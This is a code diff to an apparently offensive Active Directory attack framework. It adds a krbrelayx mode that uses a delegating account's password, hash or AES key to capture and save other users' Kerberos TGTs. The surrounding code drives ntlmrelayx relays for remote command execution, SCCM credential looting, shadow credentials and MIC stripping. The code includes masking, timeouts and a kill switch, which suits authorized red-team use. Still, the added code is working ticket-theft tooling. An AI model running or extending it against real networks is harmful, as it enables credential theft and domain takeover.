@@ -82,6 +82,10 @@ class Scenario(str, Enum):
     mssql_query = "mssql_query"          # relay to MSSQL; run a query
     sccm_policies = "sccm_policies"      # relay to SCCM MP; request policy, deobfuscate NAA (CRED-8)
     sccm_dp = "sccm_dp"                  # relay to SCCM DP; loot packages/files (CRED-6)
+    # krbrelayx.py in its unconstrained-delegation export mode: with the Kerberos keys of an
+    # account trusted for unconstrained delegation, decrypt every incoming AP-REQ that carries a
+    # delegated TGT and save it (ccache). A persistent listener like the rest; coercions feed it.
+    krbrelayx = "krbrelayx"
     # NOTE (SCCM, per subat0mik/Misconfiguration-Manager): the two scenarios above are ntlmrelayx's
     # only SCCM-NAMED relay modules (sccmpoliciesattack, sccmdpattack). The repo's other relay-based
     # SCCM techniques are generic relays to a site system and are driven with the scenarios already
@@ -174,6 +178,12 @@ class RelayStartSpec(BaseModel):
     shadow_target: str | None = None     # ldap_shadowcred: account to add the key credential to
     command: str | None = None           # smb_exec: command to run on the target
     query: str | None = None             # mssql_query: SQL to run
+    # krbrelayx (unconstrained-delegation TGT capture): the account trusted for delegation whose
+    # Kerberos keys we hold, the salt for a password login (case-sensitive), and how long the
+    # listener may stay up before the runner stops it. relay_target is the DC's address (-dc-ip).
+    account: str | None = None
+    salt: str | None = None
+    timeout_s: int = Field(default=600, ge=30, le=3600)
     # For the LDAP targets. An authentication coerced over SMB carries a MIC that a patched
     # directory refuses when it arrives at LDAP; --remove-mic strips it (CVE-2019-1040), which is
     # what The Hacker Recipes' relay page says is usually needed for SMB-to-LDAP. On by default.
@@ -220,7 +230,7 @@ class RelayStartSpec(BaseModel):
             raise ValueError("template: an AD CS template name (letters, digits, dot, dash, space)")
         return value
 
-    @field_validator("escalate_user", "shadow_target", "add_computer")
+    @field_validator("escalate_user", "shadow_target", "add_computer", "account")
     @classmethod
     def _account(cls, value: str | None) -> str | None:
         if value is None:
@@ -228,6 +238,15 @@ class RelayStartSpec(BaseModel):
         value = value.strip()
         if not value or not _SAM.match(value):
             raise ValueError("account: a single sAMAccountName (user or computer$), no control chars")
+        return value
+
+    @field_validator("salt")
+    @classmethod
+    def _salt(cls, value: str | None) -> str | None:
+        if value is None:
+            return None
+        if not value or len(value) > 256 or _CONTROL.search(value):
+            raise ValueError("salt: the account's Kerberos salt, no control characters")
         return value
 
     @field_validator("command", "query")
@@ -253,6 +272,23 @@ class RelayStartSpec(BaseModel):
             if s is not Scenario.responder_poison and (self.names or self.wpad):
                 raise ValueError("names and wpad are options of responder_poison only")
             return self
+        if s is Scenario.krbrelayx:
+            # unconstrained-delegation export mode: no relay target URI, but a DC to ask and the
+            # delegating account's name; the listener's duration is bounded by timeout_s.
+            if self.targets or self.names or self.wpad:
+                raise ValueError("targets, names and wpad are options of the Responder scenarios only")
+            if not self.relay_target:
+                raise ValueError("krbrelayx needs relay_target: the domain controller's address (-dc-ip)")
+            if not self.account:
+                raise ValueError("krbrelayx needs account: the account trusted for unconstrained delegation")
+            for name in ("template", "escalate_user", "add_computer", "shadow_target", "command", "query"):
+                if getattr(self, name) is not None:
+                    raise ValueError(f"{name} is not an option for scenario krbrelayx")
+            return self
+        if self.account is not None or self.salt is not None:
+            raise ValueError("account and salt are options of scenario krbrelayx")
+        if self.timeout_s != 600:
+            raise ValueError("timeout_s is an option of scenario krbrelayx")
         if not self.relay_target:
             raise ValueError("relay_target: the host to relay TO is missing")
         if self.targets or self.names or self.wpad:
@@ -298,6 +334,8 @@ class RelayStartSpec(BaseModel):
 
     def target_uri(self) -> str:
         """The -t value: scheme (from scenario) + host + any fixed path the scenario requires."""
+        if self.scenario is Scenario.krbrelayx:
+            raise ValueError("krbrelayx captures tickets; it has no relay target URI")
         scheme = _SCHEME[self.scenario]
         path = _FIXED_URI_PATH.get(self.scenario.value, "")
         return f"{scheme}://{self.relay_target}{path}"
@@ -307,6 +345,8 @@ def build_relay_argv(spec: RelayStartSpec, *, output_base: str) -> list[str]:
     """The ntlmrelayx argument vector for a scenario's listener. No secret here (a relay uses the
     victim's auth), so nothing is masked. output_base is a runner-written loot path. The runner
     execs this list (no shell) and keeps the process alive; coercion is a separate call."""
+    if spec.scenario is Scenario.krbrelayx:
+        raise ValueError("krbrelayx is started with build_krbrelayx_argv (it holds the delegating account's key)")
     uri = spec.target_uri()
     argv: list[str] = ["ntlmrelayx.py", "-t", uri, "-smb2support", "-of", output_base]
 
@@ -354,6 +394,135 @@ def build_relay_argv(spec: RelayStartSpec, *, output_base: str) -> list[str]:
 def render_relay_command(spec: RelayStartSpec, *, output_base: str = "<lootbase>") -> str:
     """The listener command line for the operator to see. No secret to mask on the relay side."""
     return " ".join(build_relay_argv(spec, output_base=output_base))
+
+
+# ---- krbrelayx: unconstrained-delegation TGT capture ----------------------------------------
+
+class KrbRelayStartRequest(BaseModel):
+    """A krbrelayx listener with the Kerberos keys of the account trusted for unconstrained
+    delegation (SECRET). The spec persists the account, salt and duration; the keys live only in
+    this request, revealed from the depot at bring-up and never written to the session or log."""
+
+    model_config = ConfigDict(extra="forbid")
+
+    spec: RelayStartSpec
+    password: str | None = None
+    lm_hash: str | None = None
+    nt_hash: str | None = None
+    aes_key: str | None = None
+
+    @field_validator("password")
+    @classmethod
+    def _password(cls, value: str | None) -> str | None:
+        if value is None:
+            return None
+        if not value or _CONTROL.search(value):
+            raise ValueError("password must not be empty or contain control characters")
+        return value
+
+    @field_validator("lm_hash", "nt_hash")
+    @classmethod
+    def _hash(cls, value: str | None) -> str | None:
+        if value is None:
+            return None
+        value = value.strip().lower()
+        if len(value) != 32 or not _HEX.match(value):
+            raise ValueError("a hash is 32 hex characters")
+        return value
+
+    @field_validator("aes_key")
+    @classmethod
+    def _aes(cls, value: str | None) -> str | None:
+        if value is None:
+            return None
+        value = value.strip().lower()
+        if len(value) not in (32, 64) or not _HEX.match(value):
+            raise ValueError("aes_key must be 32 (AES-128) or 64 (AES-256) hex characters")
+        return value
+
+    @model_validator(mode="after")
+    def _coherent(self) -> KrbRelayStartRequest:
+        if self.spec.scenario is not Scenario.krbrelayx:
+            raise ValueError("a krbrelayx request needs scenario krbrelayx")
+        if sum([self.password is not None, self.nt_hash is not None, self.aes_key is not None]) != 1:
+            raise ValueError("give exactly one of: password, nt_hash, aes_key")
+        if self.lm_hash is not None and self.nt_hash is None:
+            raise ValueError("lm_hash only pairs with nt_hash")
+        if self.password is not None and not self.spec.salt:
+            raise ValueError("a password login needs the account's salt (krbrelayx -s), case-sensitive")
+        return self
+
+    def _hashes(self) -> str:
+        return f"{self.lm_hash or _BLANK_LM}:{self.nt_hash}"
+
+
+def build_krbrelayx_argv(req: KrbRelayStartRequest, *, output_base: str,
+                         mask: bool = False) -> list[str]:
+    """The krbrelayx argument vector in export mode (no -t: every delegated TGT is saved to
+    output_base). A GNU timeout bounds the listener's life; the runner still kills it on stop or
+    the kill switch. mask=True stars the account's key/salt in the command recorded and shown."""
+    spec = req.spec
+    stars = "********"
+    argv = [
+        "timeout", str(spec.timeout_s),
+        "krbrelayx.py",
+        "-ip", spec.listener_ip,
+        "-l", output_base,
+        "-f", "ccache",
+        "-dc-ip", spec.relay_target,
+    ]
+    if req.password is not None:
+        argv += ["-p", stars if mask else req.password, "-s", stars if mask else (spec.salt or "")]
+    elif req.nt_hash is not None:
+        argv += ["-hashes", stars if mask else req._hashes()]
+    else:
+        argv += ["-aesKey", stars if mask else (req.aes_key or "")]
+    exempt = {output_base, stars, req.password, req.aes_key, spec.salt,
+              req._hashes() if req.nt_hash else None}
+    exempt.discard(None)  # type: ignore[arg-type]
+    for arg in argv:
+        if arg in exempt:
+            continue
+        if not _SAFE_ARG.match(arg):
+            raise ValueError(f"refusing unsafe argument: {arg!r}")
+    return argv
+
+
+def render_krbrelayx_command(req: KrbRelayStartRequest, *, output_base: str = "<lootbase>") -> str:
+    """The listener command for the operator, with the account's key and salt masked."""
+    return " ".join(build_krbrelayx_argv(req, output_base=output_base, mask=True))
+
+
+_KRB_GOT = re.compile(r"Got ticket for (?P<account>[^\s\[]+)@(?P<realm>[^\s\[]+)\s+\[(?P<service>[^\]]+)\]")
+_KRB_SAVED = re.compile(r"Saving ticket in (?P<name>\S+\.ccache)")
+_KRB_ERR = re.compile(r"^\s*\[-\]\s*(?P<msg>.+?)\s*$")
+
+
+def parse_krbrelayx(stdout: str) -> dict:
+    """krbrelayx's export-mode lines -> {tickets, saved, error}. tickets are METADATA (principal,
+    realm, service) only; saved are the .ccache names it wrote (the bytes are the runner's to read
+    and base64, never this parser's)."""
+    tickets, saved = [], []
+    for line in stdout.splitlines():
+        got = _KRB_GOT.search(line)
+        if got:
+            tickets.append({"account": got.group("account"), "realm": got.group("realm"),
+                            "service": got.group("service")})
+        save = _KRB_SAVED.search(line)
+        if save:
+            saved.append(save.group("name"))
+    error = next((match.group("msg") for match in (_KRB_ERR.match(line.strip()) for line in stdout.splitlines())
+                  if match), None)
+    return {"tickets": tickets, "saved": saved, "error": error}
+
+
+def ticket_name_parts(name: str) -> tuple[str, str]:
+    """The account and realm krbrelayx encoded in a saved ccache's name (`user@REALM_service...`).
+    Falls back to ('', '') when the name does not carry them; the metadata is then the stdout's."""
+    stem = name[:-len(".ccache")] if name.lower().endswith(".ccache") else name
+    who = stem.split("_", 1)[0]
+    account, _, realm = who.partition("@")
+    return account, realm
 
 
 # ---- the COERCION trigger (one secret of ours, masked) ---------------------------------------
